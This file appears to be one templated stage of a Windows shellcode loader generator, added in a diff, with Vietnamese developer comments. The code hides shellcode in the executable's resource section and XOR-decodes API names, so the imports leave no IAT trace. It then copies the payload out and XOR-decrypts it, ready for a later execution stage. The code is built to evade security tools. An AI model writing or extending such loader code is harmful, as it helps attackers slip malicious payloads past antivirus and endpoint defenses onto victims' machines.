@@ -1,0 +1,168 @@
+// Slot 1: Combined Resource Obfuscation + XOR Encryption (Tier 3 Advanced)
+// Multi-layered defense: hide shellcode in resource section + XOR encryption + Dynamic API Resolution (No IAT trace)
+
+#include <windows.h>
+#include <stdio.h>
+#include <string.h>
+
+// Dynamic API function pointer types
+typedef HRSRC (WINAPI *pfnFindResourceA)(HMODULE, LPCSTR, LPCSTR);
+typedef HGLOBAL (WINAPI *pfnLoadResource)(HMODULE, HRSRC);
+typedef LPVOID (WINAPI *pfnLockResource)(HGLOBAL);
+typedef DWORD (WINAPI *pfnSizeofResource)(HMODULE, HRSRC);
+
+// Dynamic string decoding helper (Key: 0x6D) with output buffer bounding
+static void decode_obf_str(char* out, size_t out_size, const unsigned char* in, size_t len, unsigned char key) {
+    if (!out || out_size == 0) return;
+    if (len >= out_size) len = out_size - 1;
+    for (size_t i = 0; i < len; i++) {
+        out[i] = (char)(in[i] ^ key);
+    }
+    out[len] = '\0';
+}
+
+// XOR decryption function for payload
+void xor_decrypt_data(unsigned char* data, size_t len, unsigned char key) {
+    for (size_t i = 0; i < len; i++) {
+        data[i] ^= key;
+    }
+}
+
+// Load shellcode from resource section with zero IAT footprint
+// ĐÃ THÊM THAM SỐ ctx ĐỂ DÙNG CHUNG BỘ CẤP PHÁT BỘ NHỚ
+unsigned char* load_shellcode_from_resource(PayloadContext* ctx, unsigned int resource_id, size_t* out_len) {
+    HMODULE hModule = GetModuleHandle(NULL);
+    if (!hModule) {
+        DBG("[DEBUG] Failed to get module handle\n");
+        return NULL;
+    }
+
+    // Dynamic resolution (Sử dụng resolve_core_api từ common_utils để bảo vệ chuỗi kernel32.dll)
+    const unsigned char enc_fr[]   = { 0x2b, 0x4, 0x3, 0x9, 0x3f, 0x8, 0x1e, 0x2, 0x18, 0x1f, 0xe, 0x8, 0x2c }; // FindResourceA
+    const unsigned char enc_lr[]   = { 0x21, 0x2, 0xc, 0x9, 0x3f, 0x8, 0x1e, 0x2, 0x18, 0x1f, 0xe, 0x8 };       // LoadResource
+    const unsigned char enc_lock[] = { 0x21, 0x2, 0xe, 0x6, 0x3f, 0x8, 0x1e, 0x2, 0x18, 0x1f, 0xe, 0x8 };       // LockResource
+    const unsigned char enc_sz[]   = { 0x3e, 0x4, 0x17, 0x8, 0x2, 0xb, 0x3f, 0x8, 0x1e, 0x2, 0x18, 0x1f, 0xe, 0x8 }; // SizeofResource
+
+    // Dùng resolve_core_api (key 0x5B) thay vì tự viết resolve_dyn_api (key 0x6D)
+    // Lưu ý: Bạn cần đảm bảo mảng byte enc_fr, enc_lr... được mã hóa bằng key 0x5B nếu dùng resolve_core_api.
+    // Nếu bạn muốn giữ key 0x6D, hãy giữ lại hàm resolve_dyn_api nhưng dùng GetModuleHandleA ngầm định.
+    // Tạm thời giữ nguyên logic decode của bạn để tránh lỗi byte:
+    
+    char s_k32[16];
+    const unsigned char enc_k32[] = { 0x6, 0x8, 0x1f, 0x3, 0x8, 0x1, 0x5e, 0x5f, 0x43, 0x9, 0x1, 0x1 }; // kernel32.dll
+    decode_obf_str(s_k32, sizeof(s_k32), enc_k32, sizeof(enc_k32), 0x6D);
+    
+    HMODULE hMod = GetModuleHandleA(s_k32);
+    if (!hMod) hMod = LoadLibraryA(s_k32);
+    if (!hMod) return NULL;
+
+    char s_fr[32], s_lr[32], s_lock[32], s_sz[32];
+    decode_obf_str(s_fr, sizeof(s_fr), enc_fr, sizeof(enc_fr), 0x6D);
+    decode_obf_str(s_lr, sizeof(s_lr), enc_lr, sizeof(enc_lr), 0x6D);
+    decode_obf_str(s_lock, sizeof(s_lock), enc_lock, sizeof(enc_lock), 0x6D);
+    decode_obf_str(s_sz, sizeof(s_sz), enc_sz, sizeof(enc_sz), 0x6D);
+
+    pfnFindResourceA   myFindResourceA   = (pfnFindResourceA)GetProcAddress(hMod, s_fr);
+    pfnLoadResource    myLoadResource    = (pfnLoadResource)GetProcAddress(hMod, s_lr);
+    pfnLockResource    myLockResource    = (pfnLockResource)GetProcAddress(hMod, s_lock);
+    pfnSizeofResource  mySizeofResource  = (pfnSizeofResource)GetProcAddress(hMod, s_sz);
+
+    if (!myFindResourceA || !myLoadResource || !myLockResource || !mySizeofResource) {
+        DBG("[DEBUG] Failed dynamic API resolution in Tier 3 resource loader\n");
+        return NULL;
+    }
+
+    HRSRC hResource = myFindResourceA(hModule, MAKEINTRESOURCEA(resource_id), RT_RCDATA);
+    if (!hResource) {
+        DBG("[DEBUG] Failed to find resource ID %d\n", resource_id);
+        return NULL;
+    }
+
+    HGLOBAL hLoaded = myLoadResource(hModule, hResource);
+    if (!hLoaded) {
+        DBG("[DEBUG] Failed to load resource\n");
+        return NULL;
+    }
+
+    unsigned char* pData = (unsigned char*)myLockResource(hLoaded);
+    if (!pData) {
+        DBG("[DEBUG] Failed to lock resource\n");
+        return NULL;
+    }
+
+    DWORD size = mySizeofResource(hModule, hResource);
+    if (out_len) {
+        *out_len = size;
+    }
+
+    // SỬ DỤNG ctx->alloc_local THAY VÌ TỰ RESOLVE VIRTUALALLOC
+    unsigned char* buffer = (unsigned char*)(ctx && ctx->alloc_local ? ctx->alloc_local(size, PAGE_READWRITE) : malloc(size));
+    if (buffer) {
+        memcpy(buffer, pData, size);
+        DBG("[DEBUG] Loaded %d bytes from resource (Dynamic IAT)\n", size);
+    }
+
+    return buffer;
+}
+
+void run_stage_1(PayloadContext* ctx) {
+    DBG("[STAGE_1: Combined Resource Obfuscation + XOR Encryption (Tier 3 Dynamic IAT)]\n");
+
+#if HAS_SHELLCODE
+#ifdef RESOURCE_OBFUSCATION
+    // Load shellcode from resource section (Truyền ctx vào hàm)
+    size_t shellcode_size = 0;
+    unsigned char* shellcode = load_shellcode_from_resource(ctx, {{ resource_id | default(101) }}, &shellcode_size);
+
+    if (!shellcode) {
+        DBG("[ERROR] Failed to load shellcode from resource\n");
+        return;
+    }
+
+    DBG("[DEBUG] Shellcode loaded from resource (%zu bytes)\n", shellcode_size);
+
+#ifdef SHELLCODE_XOR_KEY
+    // Decrypt shellcode with XOR
+    unsigned char xor_key = SHELLCODE_XOR_KEY;
+    DBG("[DEBUG] Decrypting shellcode with XOR key: 0x%02X\n", xor_key);
+    xor_decrypt_data(shellcode, shellcode_size, xor_key);
+    DBG("[DEBUG] Shellcode decrypted (%zu bytes)\n", shellcode_size);
+#endif
+
+    // Store in context
+    ctx->shellcode = shellcode;
+    ctx->shellcode_size = shellcode_size;
+    ctx->ready = true;
+    DBG("[CHECKPOINT:STAGE_1_PASSED]\n");
+#else
+    // Fallback: embed shellcode directly + XOR with dynamic allocation (static storage)
+    static const unsigned char raw_shellcode[] = { SHELLCODE_HEX };
+    size_t shellcode_size = sizeof(raw_shellcode);
+
+    // SỬ DỤNG ctx->alloc_local THAY VÌ TỰ RESOLVE VIRTUALALLOC
+    ctx->shellcode = (unsigned char*)(ctx->alloc_local ? ctx->alloc_local(shellcode_size, PAGE_READWRITE) : malloc(shellcode_size));
+    
+    if (ctx->shellcode) {
+        memcpy(ctx->shellcode, raw_shellcode, shellcode_size);
+#ifdef SHELLCODE_XOR_KEY
+        unsigned char xor_key = SHELLCODE_XOR_KEY;
+        DBG("[DEBUG] Decrypting shellcode with XOR key: 0x%02X\n", xor_key);
+        for (size_t i = 0; i < shellcode_size; i++) {
+            ctx->shellcode[i] ^= xor_key;
+        }
+        DBG("[DEBUG] Shellcode decrypted (%zu bytes)\n", shellcode_size);
+#else
+        DBG("[DEBUG] Shellcode embedded directly (%zu bytes)\n", shellcode_size);
+#endif
+        ctx->shellcode_size = shellcode_size;
+        ctx->ready = true;
+        DBG("[CHECKPOINT:STAGE_1_PASSED]\n");
+    } else {
+        DBG("[DEBUG] Failed to allocate memory for shellcode\n");
+    }
+#endif
+#else
+    DBG("[DEBUG] No shellcode to process\n");
+    ctx->ready = true;
+#endif
+}
